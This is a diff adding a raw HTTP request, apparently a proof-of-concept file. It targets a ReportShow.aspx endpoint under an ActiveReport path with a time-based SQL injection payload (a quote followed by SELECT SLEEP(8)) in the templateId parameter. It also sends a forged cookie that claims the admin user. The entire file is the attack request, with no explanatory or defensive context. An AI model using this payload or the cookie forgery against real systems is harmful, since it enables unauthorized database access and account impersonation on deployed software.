@@ -1,0 +1,6 @@
+GET /m/Dingding/ActiveReport/ReportShow.aspx?templateId=1'%3BSELECT%2BSLEEP(8)%23 HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Cookie: UserCookie={"empId":"admin","corpId": "1","loginUser":"admin"}
+User-Agent: Mozilla/5.0 (Fedora; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
